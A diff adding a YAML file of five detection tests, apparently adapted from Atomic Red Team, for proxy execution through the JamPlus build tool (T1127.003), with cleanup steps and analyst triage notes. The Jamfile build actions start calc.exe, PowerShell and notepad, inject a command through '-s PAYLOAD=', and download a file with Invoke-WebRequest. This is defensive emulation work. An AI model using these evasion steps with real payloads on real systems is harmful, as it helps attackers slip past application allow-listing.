@@ -1,0 +1,364 @@
+attack_technique: T1127.003
+display_name: 'Trusted Developer Utilities Proxy Execution: JamPlus'
+tactics:
+  - execution
+  - stealth
+description: |
+  Adversaries run commands through JamPlus, a build tool, by writing a Jamfile whose build actions are their commands; jam.exe then starts them, which can slip past rules and allow-lists that trust developer tools.
+defenses:
+  - Application control that blocks developer tools on machines that do not build software.
+tests:
+  - id: 29a7b31b-d6a3-4666-b800-76fbc636aa85
+    name: Calculator started by a JamPlus build action
+    description: Writes a Jamfile whose build action is calc.exe and runs jam.exe in that folder, so a build tool
+      starts the program.
+    source:
+      type: art
+      art_guid: 5f7f863b-b6e5-4eb3-98af-9844d194137e
+      art_name: JamPlus proxy execution - launch calc.exe via Jamfile.jam action
+      changes: JamPlus comes from the hash-pinned manifest at a fixed release (200507, the latest; ART downloads whatever
+        is latest at run time and copies Jambase.jam beside jam.exe, which this layout does not need); the Jamfile
+        goes into the test's own folder in TEMP, which cleanup removes; cleanup stops only the Calculator the test
+        started; success checks the build action ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: jamplus
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1127.003-before.txt"
+        $d = "$env:TEMP\simtest-T1127.003-1"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        @'
+        actions RunPayload
+        {
+            calc.exe
+        }
+        RunPayload payload ;
+        NotFile payload ;
+        Always payload ;
+        Depends all : payload ;
+        '@ | Set-Content -Path "$d\Jamfile.jam"
+        Push-Location $d
+        & "#{tool:jamplus}"
+        Pop-Location
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Calculator starts from the build action.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1127.003-1" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1127.003-1") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1127.003-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1127.003-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: jam.exe (JamPlus) running outside a build environment, reading Jamfiles from user or temporary folders
+        and starting cmd.exe, powershell.exe or other programs as build actions; Jamfiles whose actions run shells
+        or download files.
+      false_positives: Game and C++ build systems use JamPlus; jam.exe on ordinary workstations, or started by scripts,
+        is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1127/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1127.003/T1127.003.yaml
+      - https://github.com/jamplus/jamplus
+
+  - id: 96da2cca-f8c3-444d-9658-59e04f64e53b
+    name: PowerShell started by a JamPlus build action
+    description: Writes a Jamfile whose build action runs PowerShell to write a marker file, and runs jam.exe.
+    source:
+      type: art
+      art_guid: 51b6913b-f96a-4d18-9802-41d4c5d4f995
+      art_name: JamPlus proxy execution - launch PowerShell via Jamfile.jam action
+      changes: JamPlus comes from the hash-pinned manifest at a fixed release (200507, the latest; ART downloads whatever
+        is latest at run time and copies Jambase.jam beside jam.exe, which this layout does not need); the Jamfile
+        goes into the test's own folder in TEMP, which cleanup removes with the marker file; success checks the build
+        action ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: jamplus
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1127.003-2"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        @"
+        actions RunPayload
+        {
+            powershell.exe -NoProfile -Command "Set-Content -Path '$env:TEMP\simtest-T1127.003-marker.txt' -Value 'T1127.003 test'"
+        }
+        RunPayload payload ;
+        NotFile payload ;
+        Always payload ;
+        Depends all : payload ;
+        "@ | Set-Content -Path "$d\Jamfile.jam"
+        Push-Location $d
+        & "#{tool:jamplus}"
+        Pop-Location
+        if (-not (Test-Path "$env:TEMP\simtest-T1127.003-marker.txt")) { exit 1 }
+        exit 0
+    success_criteria: PowerShell writes the marker file.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1127.003-2" -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1127.003-marker.txt" -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1127.003-2") -or (Test-Path "$env:TEMP\simtest-T1127.003-marker.txt"))
+        { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: jam.exe (JamPlus) running outside a build environment, reading Jamfiles from user or temporary folders
+        and starting cmd.exe, powershell.exe or other programs as build actions; Jamfiles whose actions run shells
+        or download files.
+      false_positives: Game and C++ build systems use JamPlus; jam.exe on ordinary workstations, or started by scripts,
+        is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1127/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1127.003/T1127.003.yaml
+      - https://github.com/jamplus/jamplus
+
+  - id: 0d8c95ac-ebd5-4ef6-a793-ee309a5a7615
+    name: Command passed to JamPlus on its command line (-s PAYLOAD=...)
+    description: Writes a Jamfile whose action is the $(PAYLOAD) variable and passes the command in on jam.exe's command
+      line with -s, so the Jamfile itself holds no command.
+    source:
+      type: art
+      art_guid: 077fb22c-fe92-4abd-aecf-31339324864b
+      art_name: JamPlus proxy execution - payload injected via command-line variable substitution
+      changes: JamPlus comes from the hash-pinned manifest at a fixed release (200507, the latest; ART downloads whatever
+        is latest at run time and copies Jambase.jam beside jam.exe, which this layout does not need); the Jamfile
+        goes into the test's own folder in TEMP, which cleanup removes; cleanup stops only the Calculator the test
+        started; success checks the build action ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      payload_command:
+        description: Command to run through the build action.
+        type: string
+        default: calc.exe
+    dependencies:
+      - tool: jamplus
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1127.003-before.txt"
+        $d = "$env:TEMP\simtest-T1127.003-3"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        @'
+        actions RunPayload
+        {
+            $(PAYLOAD)
+        }
+        RunPayload payload ;
+        NotFile payload ;
+        Always payload ;
+        Depends all : payload ;
+        '@ | Set-Content -Path "$d\Jamfile.jam"
+        Push-Location $d
+        & "#{tool:jamplus}" -s"PAYLOAD=#{payload_command}" payload
+        Pop-Location
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: The command from the command line runs.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1127.003-3" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1127.003-3") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1127.003-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1127.003-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: jam.exe (JamPlus) running outside a build environment, reading Jamfiles from user or temporary folders
+        and starting cmd.exe, powershell.exe or other programs as build actions; Jamfiles whose actions run shells
+        or download files.
+      false_positives: Game and C++ build systems use JamPlus; jam.exe on ordinary workstations, or started by scripts,
+        is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1127/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1127.003/T1127.003.yaml
+      - https://github.com/jamplus/jamplus
+
+  - id: ebd3b129-8e7f-4150-9a77-a70213d40b93
+    name: Command run from an explicitly named Jamfile (jam -f)
+    description: Writes the build instructions to build_instructions.jam and runs jam.exe -f on it; the action starts
+      Notepad through cmd.exe.
+    source:
+      type: art
+      art_guid: cab43461-dbf0-4786-a9bc-857067272f8d
+      art_name: JamPlus proxy execution - command execution via explicitly named Jamfile
+      changes: JamPlus comes from the hash-pinned manifest at a fixed release (200507, the latest; ART downloads whatever
+        is latest at run time and copies Jambase.jam beside jam.exe, which this layout does not need); the Jamfile
+        goes into the test's own folder in TEMP, which cleanup removes; cleanup stops only the Notepad the test started
+        (ART stops every Notepad); success checks the build action ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: jamplus
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'notepad' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1127.003-before.txt"
+        $d = "$env:TEMP\simtest-T1127.003-4"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        @'
+        actions RunPayload
+        {
+            cmd.exe /c start "" notepad.exe
+        }
+        RunPayload payload ;
+        NotFile payload ;
+        Always payload ;
+        Depends all : payload ;
+        '@ | Set-Content -Path "$d\build_instructions.jam"
+        Push-Location $d
+        & "#{tool:jamplus}" -f build_instructions.jam payload
+        Pop-Location
+        $n = 0
+        for ($i = 0; $i -lt 10; $i++) { $n = @(Get-Process -Name 'notepad' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -eq 0) { exit 1 }
+        exit 0
+    success_criteria: Notepad starts from the build action.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'notepad' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1127.003-4" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1127.003-4") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1127.003-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1127.003-before.txt")
+        if (@(Get-Process -Name 'notepad' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1127.003-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: jam.exe (JamPlus) running outside a build environment, reading Jamfiles from user or temporary folders
+        and starting cmd.exe, powershell.exe or other programs as build actions; Jamfiles whose actions run shells
+        or download files.
+      false_positives: Game and C++ build systems use JamPlus; jam.exe on ordinary workstations, or started by scripts,
+        is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1127/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1127.003/T1127.003.yaml
+      - https://github.com/jamplus/jamplus
+
+  - id: 6ccd9f1a-e0c8-4f33-8f19-0272889f9384
+    name: File downloaded by a JamPlus build action
+    description: Writes a Jamfile whose build action runs PowerShell to download a file, so the download comes from
+      a build tool.
+    source:
+      type: art
+      art_guid: 424b5096-2c96-44a0-a48f-ef66bb9d5638
+      art_name: JamPlus proxy execution - payload download and execute via jam build action
+      changes: JamPlus comes from the hash-pinned manifest at a fixed release (200507, the latest; ART downloads whatever
+        is latest at run time and copies Jambase.jam beside jam.exe, which this layout does not need); the Jamfile
+        goes into the test's own folder in TEMP, which cleanup removes with the downloaded file; the URL points at
+        a fixed commit of ART's README instead of master; success checks the build action ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      download_url:
+        description: File to download.
+        type: string
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/README.md
+    dependencies:
+      - tool: jamplus
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1127.003-5"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        $a = "powershell.exe -NoProfile -Command `"Invoke-WebRequest -Uri '#{download_url}' -OutFile '$env:TEMP\simtest-T1127.003-staged.txt' -UseBasicParsing`""
+        @"
+        actions Stage
+        {
+            $a
+        }
+        Stage payload ;
+        NotFile payload ;
+        Always payload ;
+        Depends all : payload ;
+        "@ | Set-Content -Path "$d\Jamfile.jam"
+        Push-Location $d
+        & "#{tool:jamplus}"
+        Pop-Location
+        if (-not (Test-Path "$env:TEMP\simtest-T1127.003-staged.txt")) { exit 1 }
+        exit 0
+    success_criteria: The build action downloads the file.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1127.003-5" -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1127.003-staged.txt" -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1127.003-5") -or (Test-Path "$env:TEMP\simtest-T1127.003-staged.txt"))
+        { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: jam.exe (JamPlus) running outside a build environment, reading Jamfiles from user or temporary folders
+        and starting cmd.exe, powershell.exe or other programs as build actions; Jamfiles whose actions run shells
+        or download files.
+      false_positives: Game and C++ build systems use JamPlus; jam.exe on ordinary workstations, or started by scripts,
+        is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1127/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1127.003/T1127.003.yaml
+      - https://github.com/jamplus/jamplus
